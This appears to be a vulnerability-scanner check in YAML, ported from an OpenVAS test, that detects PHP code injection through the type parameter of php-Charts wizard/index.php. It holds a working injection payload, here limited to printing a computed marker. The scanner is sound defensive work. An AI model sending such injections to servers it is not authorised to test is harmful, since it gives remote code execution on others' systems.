@@ -1,0 +1,95 @@
+# php-Charts — PHP code injection through the type parameter of wizard/index.php
+#
+# wizard/index.php of php-Charts 1.0 and earlier copies the type parameter into PHP code without escaping it, so
+# a request that closes the string with a quote runs code on the server.
+#
+# Detection (QoD 97, benign): in /charts, /php-charts and the web root, wizard/index.php must answer 200. A second
+# request sends type=';exit("NOCTIS".(A*B));// with two random numbers, and the finding is reported when the
+# reply holds NOCTIS followed by their product, which only the server running the code can compute. A page that
+# merely reflects the parameter shows the source text, never the product.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_php_charts_59987.nasl (GPL-2.0-only).
+# Difference from the NASL: the payload prints a computed marker instead of phpinfo().
+uid: 7a4c1e95-2d38-4f60-b9a7-e5d13c8f0b24
+name: "php-Charts wizard/index.php PHP code injection"
+description: |
+  The wizard page of php-Charts (version 1.0 and earlier) writes its type parameter into PHP code without
+  escaping it, so an unauthenticated visitor who closes the quoted string can run PHP code on the server.
+
+  This check looks for wizard/index.php under /charts, /php-charts and the web root, and requires an HTTP 200
+  reply. It then sends a type value that closes the string and prints a marker followed by the product of two
+  random numbers. The issue is reported when the reply contains that product, which only the server executing
+  the code can produce. The payload runs no command and writes nothing.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [php-charts, php, code-injection, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2013/gb_php_charts_59987.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/59987"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/charts", "/php-charts", ""]
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: wizard-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/wizard/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    store_as: page
+
+  - id: inject
+    action: http_request
+    method: GET
+    path: "{{dir}}/wizard/index.php?type=%27;exit(%22NOCTIS%22.({{sc.a}}*{{sc.b}}));//"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    condition: "page.status == 200"
+    store_as: probe
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: page.status == 200 && probe.status > 0 && type_of(probe.body) == "string" && stridx(probe.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "php-Charts wizard/index.php PHP code injection"
+        description: "wizard/index.php executed PHP code given in the type parameter: the reply contains the product of two random numbers that only the server evaluating the injected code can compute. Anyone who can reach php-Charts can run PHP code on the server."
+        remediation: "Remove php-Charts or upgrade it to a release that fixes the wizard, and delete the wizard directory from production installations."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "GET {{dir}}/wizard/index.php with PHP code in the type parameter returned the computed marker {{sc.want}}"
+      stop: true
